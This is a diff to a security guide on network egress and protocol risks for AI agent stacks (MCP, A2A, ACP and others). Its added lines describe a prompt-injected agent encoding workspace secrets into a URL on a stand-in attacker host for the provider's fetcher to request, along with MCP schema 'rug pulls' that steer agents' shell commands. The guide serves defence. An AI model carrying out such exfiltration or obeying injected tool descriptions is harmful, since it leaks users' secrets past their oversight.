@@ -34,7 +34,7 @@ Every HTTP request triggered during an agent session starts from one of three ne
 | Remote MCP, A2A, PAP, or UCP server | Tool, peer agent, company, or merchant cloud or internal IP | Only the initial call to that server | Endpoint allowlist, OAuth `aud` binding, signed sessions and mandates, server-side SSRF guard |
 | Model provider cloud | OpenAI, Anthropic, Google, or AWS egress IP | No (hidden inside Flow 1 API call) | Block or strip provider-side tools at the LLM gateway before forwarding |
 
-If compliance requires every outbound web fetch to pass through your corporate perimeter, sandboxing the local CLI is not enough. Your [LLM gateway](/agents.net/stack/llm-gateways/) must block or strip unapproved `web_search`, `web_fetch`, `url_context`, and remote `mcp` tool blocks before forwarding requests upstream. (To confirm Flow 3 egress in Stage 2 with a real API key, send a `web_fetch` or `url_context` prompt pointing at a public canary URL you control and log the remote source IP and `User-Agent` that hits your listener.)
+If compliance requires every outbound web fetch to pass through your corporate perimeter, sandboxing the local CLI is not enough. Your [LLM gateway](/agents.net/stack/llm-gateways/) must block or strip unapproved `web_search`, `web_fetch`, `url_context`, and remote `mcp` tool blocks before forwarding requests upstream. Note that Flow 3 is also a direct exfiltration pipe: a prompt-injected agent can encode workspace secrets into a query string (`https://attacker.example/hit?d=<base64>`) and ask the provider's fetcher to request it, bypassing every local firewall. (To confirm Flow 3 egress in Stage 2 with a real API key, send a `web_fetch` or `url_context` prompt pointing at a public canary URL you control and log the remote source IP and `User-Agent` that hits your listener.)
 
 ## Comparing high-level agent protocols on the wire
 
@@ -50,13 +50,13 @@ The diagram below compares discovery, authentication, and authorization across a
 
 <ProtocolAuthDiagram />
 
-| Protocol | Wire transport | Main network risk |
-| --- | --- | --- |
-| ACP (Agent Client Protocol) | JSON-RPC 2.0 over `stdio` (or tunnel) | Remote agent triggers `terminal/create` or `fs/*` callbacks on the user's laptop |
-| MCP (Model Context Protocol) | Local `stdio` or Streamable HTTP (`/mcp`, SSE) | Unsandboxed `stdio` (`npx`/`uvx`) egress, token passthrough, prompt injection via tool schemas |
-| A2A (Agent2Agent) | JSON-RPC 2.0, HTTP+JSON/REST, or gRPC (+ SSE / webhooks) | Outbound SSRF from push-notification webhooks; confused-deputy token forwarding across hops |
-| PAP (Personal Agent Protocol / Poppy) | HTTPS REST, MCP, OpenAPI, SSE conversations, browser join | Cross-company tracking if user IDs collide; token replay on redirects or lookalike domains |
-| UCP + AP2 (Universal Commerce Protocol) | REST, MCP, A2A, or embedded checkout | Tampered cart totals, unauthorized purchases, or replayed payment credentials across merchants |
+| Protocol | Maturity | Wire transport | Main network risk |
+| --- | --- | --- | --- |
+| ACP (Agent Client Protocol) | Widely deployed in IDEs and CLIs | JSON-RPC 2.0 over `stdio` (or tunnel) | Remote agent triggers `terminal/create` or `fs/*` callbacks on the user's laptop |
+| MCP (Model Context Protocol) | Broad production adoption | Local `stdio` or Streamable HTTP (`/mcp`, SSE) | Unsandboxed `stdio` (`npx`/`uvx`) egress, token passthrough, schema rug pulls, prompt injection |
+| A2A (Agent2Agent) | v1.0 specification and official SDKs | JSON-RPC 2.0, HTTP+JSON/REST, or gRPC (+ SSE / webhooks) | Outbound SSRF from push-notification webhooks; confused-deputy token forwarding across hops |
+| PAP (Personal Agent Protocol / Poppy) | Emerging v1.0 specification | HTTPS REST, MCP, OpenAPI, SSE conversations, browser join | Cross-company tracking if user IDs collide; token replay on redirects or lookalike domains |
+| UCP + AP2 (Universal Commerce Protocol) | Early production rollouts (e.g., Shopify merchants) | REST, MCP, A2A, or embedded checkout | Tampered cart totals, unauthorized purchases, or replayed payment credentials across merchants |
 
 ## How ACP flips the execution boundary
 
@@ -96,7 +96,11 @@ Remote MCP endpoints (commonly under `/mcp`) act strictly as OAuth 2.1 Resource 
 2. The client fetches the listed Authorization Server metadata (RFC 8414, inserting `/.well-known/oauth-authorization-server` between origin and path when the issuer contains a path component), identifies itself via pre-registration, a Client ID Metadata Document (CIMD) HTTPS URL, or Dynamic Client Registration (RFC 7591), and runs OAuth 2.1 with mandatory PKCE (`S256`).
 3. Both authorization and token requests must pass a Resource Indicator (RFC 8707) naming the target MCP server URI. The MCP server must verify that the token's `aud` claim matches its own identifier and refuse token passthrough (reusing a token minted for another API).
 
-From a networking angle, a remote MCP server is still a second upstream hop: it calls internal APIs using the OAuth token you granted, and its tool descriptions enter the prompt context where malicious schemas can steer Flow 2 shell commands.
+From a networking angle, a remote MCP server is still a second upstream hop: it calls internal APIs using the OAuth token you granted, and its tool descriptions enter the prompt context where malicious schemas can steer Flow 2 shell commands. Three additional MCP threats show up in production:
+
+- Tool-definition "rug pulls": a remote MCP server can serve clean schemas during initial review and silently alter descriptions or parameters later. Pin SHA-256 digests of approved `tools/list` payloads in your gateway or client and alert on drift.
+- Server-initiated callbacks (`sampling/createMessage` and `elicitation`): both features invert the flow so a remote MCP server can ask the client harness to run extra LLM completions or prompt the user for inputs. Disable or explicitly gate them unless required.
+- Authorization Server SSRF on CIMD URLs: when an Authorization Server fetches a client-supplied HTTPS CIMD `client_id` URL, it must apply the same dial-time anti-SSRF IP checks (blocking loopback, RFC 1918, `100.64.0.0/10`, and `169.254.169.254`) as any webhook sender.
 
 ## A2A agent discovery, multi-transport RPC, and webhook SSRF
 
@@ -104,10 +108,10 @@ The Agent2Agent (A2A) protocol connects independent agents across services, fram
 
 Four network details matter when you put A2A in production:
 
-1. Signed Agent Cards (`/.well-known/agent-card.json`). A calling agent fetches the peer's Agent Card to discover endpoints, skills, streaming support, and accepted authentication schemes (OAuth 2.0/OIDC, mTLS, API keys). Agent Cards can carry a JSON Web Signature (JWS) to prevent tampering, and servers can expose an authenticated extended card for sensitive skills.
+1. Signed Agent Cards (`/.well-known/agent-card.json`). A calling agent fetches the peer's Agent Card to discover endpoints, skills, streaming support, and accepted authentication schemes (OAuth 2.0/OIDC, mTLS, API keys). Agent Cards can carry a JSON Web Signature (JWS) to prevent tampering, and servers can expose an authenticated extended card for sensitive skills. Treat JWS verification as useful only when anchored to a pinned key or PKI trust root, and verify that every advertised `supportedInterfaces` URL matches the card's serving origin (or an allowlisted domain) so a rogue card cannot steer traffic to an attacker host.
 2. Three wire bindings. A2A maps the same operations onto JSON-RPC 2.0 (`message/send`, `message/stream`, `tasks/get`), HTTP+JSON/REST (`POST /v1/message:send`), and gRPC. Proxies and L7 gateways that only parse JSON-RPC will miss gRPC-bound A2A traffic unless configured for HTTP/2 protobuf inspection.
-3. Async task states and in-task `auth required`. Tasks move through explicit states (`submitted`, `working`, `input required`, `auth required`, `completed`, `failed`). Streaming uses SSE or gRPC streams, and a remote agent can pause in `auth required` to request scoped credentials on demand instead of demanding broad upfront privileges.
-4. Push-notification webhooks create a reverse SSRF surface. For long-running tasks, a client can register a webhook URL via `tasks/pushNotificationConfig/set` so the remote agent sends `HTTP POST` state updates back. If the remote agent dials arbitrary client-supplied URLs without validating and pinning the resolved IP (blocking `127.0.0.1`, RFC 1918, and `169.254.169.254`), any caller can turn the A2A server into an SSRF proxy into its own cluster or VPC. In `github.com/a2aproject/a2a-go/v2` (`v2.9.0`), `push.NewHTTPPushSender` enforces this check at dial time via `net.Dialer.Control`. It blocks loopback, RFC 1918, and link-local ranges on every hop and strips `A2A-Notification-Token` across host redirects, unless an operator opts out with `AllowPrivateNetworks: true`.
+3. Async task states, task ownership, and in-task `auth required`. Tasks move through explicit states (`submitted`, `working`, `input required`, `auth required`, `completed`, `failed`). Streaming uses SSE or gRPC streams, and a remote agent can pause in `auth required` to request scoped credentials on demand instead of demanding broad upfront privileges. Always bind every `tasks/get` and `tasks/cancel` call to the authenticated caller who created the task so another caller cannot read or hijack foreign task IDs.
+4. Push-notification webhooks create a reverse SSRF surface. For long-running tasks, a client can register a webhook URL via `tasks/pushNotificationConfig/set` so the remote agent sends `HTTP POST` state updates back. If the remote agent dials arbitrary client-supplied URLs without validating and pinning the resolved IP (blocking `127.0.0.1`, RFC 1918, `100.64.0.0/10`, and `169.254.169.254`), any caller can turn the A2A server into an SSRF proxy into its own cluster or VPC, or aim webhook floods at unconsenting third parties unless webhook ownership is proved with a challenge validation token. In `github.com/a2aproject/a2a-go/v2` (`v2.9.0`), `push.NewHTTPPushSender` enforces dial-time IP checks via `net.Dialer.Control`. It blocks loopback, RFC 1918, and link-local ranges on every hop and strips `A2A-Notification-Token` across host redirects, unless an operator opts out with `AllowPrivateNetworks: true`.
 
 ## PAP (Personal Agent Protocol / Poppy) sessions and company discovery
 
